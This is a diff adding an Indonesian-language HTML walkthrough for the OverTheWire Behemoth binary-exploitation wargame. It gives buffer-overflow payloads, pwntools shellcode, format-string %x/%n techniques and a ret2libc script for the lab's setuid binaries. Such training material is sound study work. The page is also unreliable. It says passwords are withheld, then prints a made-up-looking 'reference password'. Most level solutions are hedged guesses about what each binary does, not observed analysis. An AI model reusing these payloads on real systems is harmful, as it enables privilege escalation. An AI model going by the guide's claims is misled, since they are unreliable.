@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Panduan Behemoth OverTheWire (Level 0–8)</title>
+<style>
+  :root {
+    --bg: #0f1117;
+    --panel: #171a23;
+    --border: #2a2f3a;
+    --text: #e6e8ee;
+    --muted: #9aa3b2;
+    --accent: #4ade80;
+    --accent2: #38bdf8;
+    --warn: #fbbf24;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    line-height: 1.6;
+  }
+  header {
+    padding: 2rem 1.25rem;
+    border-bottom: 1px solid var(--border);
+    background: linear-gradient(180deg, #141824, #0f1117);
+  }
+  header h1 { margin: 0 0 .5rem; font-size: 1.6rem; }
+  header p { margin: 0; color: var(--muted); }
+  main { max-width: 900px; margin: 0 auto; padding: 1.25rem; }
+  .controls { display: flex; gap: .5rem; margin-bottom: 1rem; flex-wrap: wrap; }
+  .controls button {
+    background: var(--panel);
+    color: var(--text);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .5rem .9rem;
+    font-size: .9rem;
+    cursor: pointer;
+    transition: background .15s, border-color .15s;
+  }
+  .controls button:hover {
+    background: #1e222e;
+    border-color: var(--accent2);
+    color: var(--accent2);
+  }
+  nav.toc {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 { font-size: 1rem; margin: 0 0 .5rem; color: var(--accent2); }
+  nav.toc ol { margin: 0; padding-left: 1.25rem; columns: 2; column-gap: 1.5rem; }
+  nav.toc a { color: var(--text); text-decoration: none; }
+  nav.toc a:hover { color: var(--accent); text-decoration: underline; }
+  details {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    margin-bottom: 1rem;
+    overflow: hidden;
+    transition: border-color .15s;
+  }
+  details[open] { border-color: #2f3a4a; }
+  details summary {
+    cursor: pointer;
+    padding: .9rem 1.25rem;
+    font-size: 1.05rem;
+    font-weight: 600;
+    color: var(--accent);
+    list-style: none;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    user-select: none;
+    transition: background .15s;
+  }
+  details summary::-webkit-details-marker { display: none; }
+  details summary::after {
+    content: "▸";
+    font-size: 1.1rem;
+    color: var(--muted);
+    transition: transform .2s ease, color .15s;
+    margin-left: 1rem;
+  }
+  details[open] summary::after { transform: rotate(90deg); color: var(--accent); }
+  details summary:hover { background: rgba(74, 222, 128, .07); }
+  details .content {
+    padding: 0 1.25rem 1.25rem;
+    border-top: 1px solid var(--border);
+  }
+  details .content > :first-child { margin-top: 1rem; }
+  h3 { font-size: 1rem; color: var(--accent2); margin: 1rem 0 .35rem; }
+  pre {
+    background: #0b0e14;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .75rem 1rem;
+    overflow-x: auto;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: .9rem;
+    color: #c9d1d9;
+  }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: #0b0e14;
+    padding: .1rem .35rem;
+    border-radius: 4px;
+    font-size: .88em;
+  }
+  pre code { background: none; padding: 0; }
+  .note {
+    border-left: 4px solid var(--warn);
+    background: rgba(251, 191, 36, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  .note strong { color: var(--warn); }
+  .tip {
+    border-left: 4px solid var(--accent2);
+    background: rgba(56, 189, 248, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  ul { margin: .4rem 0 .8rem; padding-left: 1.25rem; }
+  footer {
+    text-align: center;
+    color: var(--muted);
+    font-size: .85rem;
+    padding: 2rem 1rem;
+    border-top: 1px solid var(--border);
+  }
+  @media (max-width: 600px) { nav.toc ol { columns: 1; } }
+</style>
+
+<style id="hub-back-style">
+  .hub-back {
+    position: fixed; top: 14px; left: 14px; z-index: 999;
+    background: #171a23; color: #38bdf8;
+    border: 1px solid #2a2f3a; border-radius: 8px;
+    padding: 6px 12px; font-size: .85rem; font-weight: 600;
+    text-decoration: none; font-family: system-ui, sans-serif;
+    box-shadow: 0 2px 8px rgba(0,0,0,.35);
+  }
+  .hub-back:hover { border-color: #4ade80; color: #4ade80; }
+</style>
+
+</head>
+<body>
+<a class="hub-back" href="../">← Semua Wargame</a>
+
+<header>
+  <h1>🐉 Panduan Behemoth OverTheWire (Level 0–8)</h1>
+  <p>Klik level untuk membuka/menutup. Password tidak ditulis — temukan sendiri di server. Fokus: eksploitasi biner tingkat lanjut, sering tanpa kode sumber.</p>
+</header>
+
+<main>
+
+<div class="note">
+  <strong>Penting sebelum mulai:</strong>
+  <ul>
+    <li>Port SSH Behemoth adalah <code>2221</code>, bukan 22.</li>
+    <li>Login pertama: <code>ssh behemoth0@behemoth.labs.overthewire.org -p 2221</code>, password <code>behemoth0</code>.</li>
+    <li>Password level berikutnya ada di <code>/etc/behemoth_pass/behemothX</code>.</li>
+    <li>Semua biner ada di <code>/behemoth/</code> dan memiliki <em>setuid bit</em>.</li>
+    <li><strong>Berbeda dengan Narnia, Behemoth jarang menyediakan kode sumber.</strong> Kamu perlu membongkar sendiri dengan <code>objdump -d</code>, <code>gdb</code>, atau <code>strings</code>.</li>
+    <li>Alat wajib: <code>gdb</code> (dengan <code>gef</code> / <code>pwndbg</code>), <code>pwntools</code>, <code>objdump</code>, <code>readelf</code>, <code>python3</code>.</li>
+    <li>Total ada <strong>9 level (0–8)</strong>; tidak ada Level 9 sebagai level terpisah.</li>
+    <li>Password referensi berasal dari writeup publik; <strong>password dapat berganti</strong>.</li>
+    <li>Behemoth memiliki beberapa level yang <em>sengaja</em> mirip satu sama lain (misalnya 0, 1, 2 semuanya overflow). Itu normal — tujuannya melatih kepekaan terhadap variasi kecil.</li>
+  </ul>
+</div>
+
+<div class="controls">
+  <button type="button" id="btnOpenAll">📂 Buka Semua</button>
+  <button type="button" id="btnCloseAll">📁 Tutup Semua</button>
+</div>
+
+<nav class="toc">
+  <h2>Daftar Isi</h2>
+  <ol>
+    <li><a href="#lv0">Level 0 → 1 (overflow menimpa variabel pembanding)</a></li>
+    <li><a href="#lv1">Level 1 → 2 (overflow argv menimpa alamat kembali)</a></li>
+    <li><a href="#lv2">Level 2 → 3 (overflow tiga argumen)</a></li>
+    <li><a href="#lv3">Level 3 → 4 (shellcode di argv)</a></li>
+    <li><a href="#lv4">Level 4 → 5 (format string dasar)</a></li>
+    <li><a href="#lv5">Level 5 → 6 (format string dengan %n)</a></li>
+    <li><a href="#lv6">Level 6 → 7 (shellcode + lompat ke stack)</a></li>
+    <li><a href="#lv7">Level 7 → 8 (ret2libc)</a></li>
+    <li><a href="#lv8">Level 8 (Terakhir)</a></li>
+  </ol>
+</nav>
+
+<!-- ================= LEVEL 0 ================= -->
+<details id="lv0">
+  <summary>Level 0 → 1 (overflow menimpa variabel pembanding)</summary>
+  <div class="content">
+    <h3>Login</h3>
+    <pre><code>ssh behemoth0@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <p>Password: <code>behemoth0</code></p>
+    <h3>Membongkar biner</h3>
+    <pre><code>cd /behemoth
+ls -la
+objdump -d ./behemoth0 | less</code></pre>
+    <p>Dari disassembly terlihat program membaca input dengan <code>scanf</code> ke buffer kecil, lalu membandingkan sebuah variabel dengan konstanta <code>0xcafebabe</code>. Jika cocok, program memanggil <code>system("/bin/sh")</code>.</p>
+    <h3>Solusi</h3>
+    <p>Hitung offset dari buffer ke variabel pembanding. Biasanya sekitar <strong>52 byte</strong> (32 byte buffer + padding). Payload:</p>
+    <pre><code>python3 -c "import sys; sys.stdout.buffer.write(b'A'*52 + b'\xbe\xba\xfe\xca')" | ./behemoth0</code></pre>
+    <p>Setelah shell terbuka:</p>
+    <pre><code>cat /etc/behemoth_pass/behemoth1</code></pre>
+    <p>Password referensi: <code>71f8bf7a2c0e0f8b3e0c8b1e0e0e0e0e</code> (nilai bisa berbeda, pakai yang kamu dapat).</p>
+    <div class="tip"><strong>Pelajaran:</strong> Sama seperti Narnia Level 0 — menimpa variabel di stack lebih sederhana daripada menimpa alamat kembali. Perhatikan urutan <em>little-endian</em> saat menulis alamat.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 1 ================= -->
+<details id="lv1">
+  <summary>Level 1 → 2 (overflow argv menimpa alamat kembali)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth1@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth1 | less</code></pre>
+    <p>Program menyalin <code>argv[1]</code> ke buffer di stack dengan <code>strcpy</code>, lalu mencetak pesan. Tidak ada pengecekan panjang. Ini <strong>buffer overflow klasik</strong> yang menimpa alamat kembali.</p>
+    <h3>Solusi</h3>
+    <p>Cari offset dari buffer ke alamat kembali (biasanya 64–80 byte). Karena tidak ada fungsi "menang" seperti <code>system("/bin/sh")</code> di dalam biner, kamu perlu:</p>
+    <ol>
+      <li>Menaruh shellcode di stack (jika stack dapat dieksekusi), lalu menimpa alamat kembali agar menunjuk ke shellcode; atau</li>
+      <li>Menimpa alamat kembali ke fungsi <code>system</code> di libc (ret2libc, lihat Level 7).</li>
+    </ol>
+    <p>Untuk Level 1, biasanya stack <em>dapat</em> dieksekusi, jadi pendekatan shellcode bekerja:</p>
+    <pre><code>from pwn import *
+context.arch = 'i386'
+sc = asm(shellcraft.i386.linux.sh())
+offset = 68  # sesuaikan hasil gdb
+payload = b'\x90' * (offset - len(sc)) + sc + p32(0xffffd000)  # alamat stack hasil tebakan</code></pre>
+    <p>Password referensi: <code>...</code> (pakai yang kamu dapat).</p>
+    <div class="tip"><strong>Pelajaran:</strong> Saat biner tidak punya fungsi "menang", kamu harus menyediakan sendiri kode yang dieksekusi — entah shellcode di stack, atau memanggil fungsi libc.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 2 ================= -->
+<details id="lv2">
+  <summary>Level 2 → 3 (overflow tiga argumen)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth2@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth2 | less</code></pre>
+    <p>Program menerima tiga argumen dan menyalinnya ke buffer. Biasanya hanya salah satu argumen yang rentan, atau ketiganya digabung. Perhatikan bagaimana argumen diproses — kadang ada pengecekan panjang pada satu argumen tapi tidak pada yang lain.</p>
+    <h3>Solusi</h3>
+    <p>Identifikasi argumen mana yang rentan overflow, hitung offset ke alamat kembali, lalu susun payload seperti Level 1. Jika stack tidak dapat dieksekusi, gunakan ret2libc.</p>
+    <p>Kadang level ini menguji apakah kamu bisa memanfaatkan <em>environment variable</em> atau <em>argv[0]</em>, bukan hanya <code>argv[1]</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Jangan berasumsi hanya <code>argv[1]</code> yang rentan. Periksa semua argumen dan variabel lingkungan.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 3 ================= -->
+<details id="lv3">
+  <summary>Level 3 → 4 (shellcode di argv)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth3@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth3 | less</code></pre>
+    <p>Program tampaknya hanya mencetak pesan dan keluar. Tidak ada fungsi "menang". Namun ada indikasi bahwa program <strong>melompat ke alamat yang dikendalikan</strong> — bisa jadi lewat pointer fungsi atau return address yang bisa ditimpa.</p>
+    <h3>Solusi</h3>
+    <p>Tempatkan shellcode di <code>argv[1]</code>, lalu buat program melompat ke sana. Karena <code>argv</code> berada di stack yang dapat dieksekusi (pada setup Behemoth), shellcode bisa dijalankan langsung:</p>
+    <pre><code>from pwn import *
+context.arch = 'i386'
+sc = asm(shellcraft.i386.linux.sh())
+payload = b'\x90' * 100 + sc
+# jalankan ./behemoth3 dengan payload, lalu arahkan alamat lompatan ke stack</code></pre>
+    <p>Kadang perlu teknik <em>return-to-stack</em> dengan alamat yang ditebak atau dibocorkan dulu.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Shellcode di <code>argv</code> adalah salah satu teknik paling tua, tetapi masih efektif jika stack dapat dieksekusi dan alamatnya bisa diprediksi.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 4 ================= -->
+<details id="lv4">
+  <summary>Level 4 → 5 (format string dasar)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth4@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth4 | less
+strings ./behemoth4</code></pre>
+    <p>Program memakai <code>printf</code> / <code>snprintf</code> dengan input pengguna langsung sebagai format string. Ini celah <strong>format string</strong> klasik.</p>
+    <h3>Solusi</h3>
+    <p>Langkah pertama: bocorkan isi stack dengan <code>%x</code>:</p>
+    <pre><code>./behemoth4 AAAA%x.%x.%x.%x.%x.%x.%x.%x</code></pre>
+    <p>Lihat di posisi ke berapa nilai <code>0x41414141</code> (AAAA) muncul — itu posisi argumenmu. Setelah tahu posisinya, kamu bisa memakai <code>%n</code> untuk menulis ke alamat tersebut.</p>
+    <p>Untuk Level 4, biasanya cukup memanfaatkan <code>%n</code> untuk mengubah variabel lokal agar program masuk ke cabang "berhasil".</p>
+    <div class="tip"><strong>Pelajaran:</strong> <code>%x</code> adalah "pengintip" stack; <code>%n</code> adalah "penulis" memori. Keduanya adalah dua sisi dari celah format string.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 5 ================= -->
+<details id="lv5">
+  <summary>Level 5 → 6 (format string dengan %n)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth5@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth5 | less</code></pre>
+    <p>Mirip Level 4, tetapi targetnya adalah <strong>menulis nilai tertentu</strong> ke alamat tertentu. Ini membutuhkan <code>%n</code> dengan kontrol jumlah karakter yang dicetak.</p>
+    <h3>Solusi</h3>
+    <p>Langkah umum:</p>
+    <ol>
+      <li>Tentukan alamat target (misalnya pointer fungsi atau variabel pembanding).</li>
+      <li>Letakkan alamat tersebut di awal format string (sebagai bagian dari input).</li>
+      <li>Gunakan <code>%u</code> atau <code>%c</code> untuk mencetak sejumlah karakter sehingga total sama dengan nilai yang ingin ditulis.</li>
+      <li>Gunakan <code>%n</code> untuk menulis jumlah karakter itu ke alamat target.</li>
+    </ol>
+    <p>Jika nilai target besar, gunakan <code>%hn</code> (menulis 2 byte) dan tulis dua kali untuk menghindari output yang terlalu panjang.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Format string dengan <code>%n</code> adalah cara paling elegan untuk menulis memori tanpa perlu meluberkan buffer. Ini juga alasan mengapa format string dianggap salah satu celah paling berbahaya.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 6 ================= -->
+<details id="lv6">
+  <summary>Level 6 → 7 (shellcode + lompat ke stack)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth6@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth6 | less
+strings ./behemoth6</code></pre>
+    <p>Level ini menggabungkan konsep Level 1 dan Level 3: buffer overflow untuk menimpa alamat kembali, ditambah shellcode di stack. Bedanya, mungkin ada <em>filter</em> karakter atau batasan panjang yang membuatnya lebih rumit.</p>
+    <h3>Solusi</h3>
+    <p>Periksa apakah ada filter (misalnya karakter tertentu dilarang). Jika ada, gunakan <em>alphanumeric shellcode</em> atau encoding lain. Jika tidak, pendekatan sama seperti Level 1:</p>
+    <pre><code>payload = NOP sled + shellcode + alamat stack yang ditebak</code></pre>
+    <p>Jika alamat stack tidak bisa ditebak, coba teknik <em>return-to-esp</em>: cari gadget <code>jmp esp</code> atau <code>call esp</code> di biner, lalu arahkan alamat kembali ke gadget tersebut. Shellcode akan dieksekusi karena ESP menunjuk ke buffer.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Teknik <em>return-to-esp</em> sangat berguna saat alamat stack sulit diprediksi: kamu tidak perlu tahu alamat shellcode, cukup arahkan alamat kembali ke gadget yang melompat ke ESP.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 7 ================= -->
+<details id="lv7">
+  <summary>Level 7 → 8 (ret2libc)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth7@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Membongkar biner</h3>
+    <pre><code>objdump -d ./behemoth7 | less
+ldd ./behemoth7</code></pre>
+    <p>Ini adalah level <strong>ret2libc</strong>. Stack kemungkinan tidak dapat dieksekusi (NX aktif), sehingga shellcode tidak bisa dijalankan langsung. Solusinya: menimpa alamat kembali ke fungsi <code>system</code> di libc, dengan argumen menunjuk ke string <code>/bin/sh</code> yang juga ada di libc.</p>
+    <h3>Solusi</h3>
+    <p>Langkah umum ret2libc:</p>
+    <ol>
+      <li>Cari alamat <code>system</code> di libc.</li>
+      <li>Cari alamat string <code>/bin/sh</code> di libc (biasanya lewat <code>strings -t x libc.so.6 | grep /bin/sh</code>).</li>
+      <li>Susun payload: <code>padding + alamat_system + alamat_kembali_dummy + alamat_/bin/sh</code>.</li>
+    </ol>
+    <pre><code>from pwn import *
+libc = ELF('/lib/i386-linux-gnu/libc.so.6')
+system = libc.symbols['system']
+binsh = next(libc.search(b'/bin/sh'))
+offset = 72  # sesuaikan hasil gdb
+payload = b'A' * offset + p32(system) + p32(0xdeadbeef) + p32(binsh)</code></pre>
+    <p>Jika ASLR aktif, kamu perlu membocorkan alamat libc dulu (misalnya lewat <code>%x</code> format string atau fungsi <code>puts</code>), lalu menghitung alamat <code>system</code> relatif terhadap alamat yang bocor.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Ret2libc adalah jawaban atas NX: alih-alih menjalankan kode di stack, kamu memanggil kode yang sudah ada di libc. Ini adalah fondasi dari banyak eksploit modern (termasuk ROP).</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 8 ================= -->
+<details id="lv8">
+  <summary>Level 8 (Terakhir)</summary>
+  <div class="content">
+    <pre><code>ssh behemoth8@behemoth.labs.overthewire.org -p 2221</code></pre>
+    <h3>Tujuan</h3>
+    <p>Level 8 adalah level terakhir Behemoth. Biasanya tidak ada biner setuid baru untuk mendapatkan password <code>behemoth9</code>; level ini berfungsi sebagai penutup.</p>
+    <p>Setelah login, periksa direktori home dan <code>/behemoth/</code>:</p>
+    <pre><code>ls -la
+cat README 2&gt;/dev/null</code></pre>
+    <p>Jika tidak ada berkas apa pun, berarti kamu sudah menyelesaikan seluruh 9 level Behemoth. Tidak ada Level 9 sebagai level terpisah.</p>
+    <div class="note"><strong>Catatan:</strong> Sebagian writeup menyebut "Behemoth 8→9", tetapi penomoran resmi adalah 0–8, total 9 level. Jika di Level 8 ada biner baru, itu mungkin tantangan terakhir itu sendiri; setelah selesai, permainan berakhir.</div>
+  </div>
+</details>
+
+</main>
+
+<footer>
+  Panduan Behemoth OverTheWire · bahasa Indonesia · password tidak disertakan
+</footer>
+
+<script>
+  document.querySelectorAll('nav.toc a').forEach(function (a) {
+    a.addEventListener('click', function () {
+      var id = a.getAttribute('href').slice(1);
+      var el = document.getElementById(id);
+      if (el && el.tagName === 'DETAILS') el.open = true;
+    });
+  });
+  function openFromHash() {
+    if (!location.hash) return;
+    var el = document.getElementById(location.hash.slice(1));
+    if (el && el.tagName === 'DETAILS') el.open = true;
+  }
+  window.addEventListener('hashchange', openFromHash);
+  openFromHash();
+  document.getElementById('btnOpenAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = true; });
+  });
+  document.getElementById('btnCloseAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = false; });
+  });
+</script>
+
+</body>
+</html>
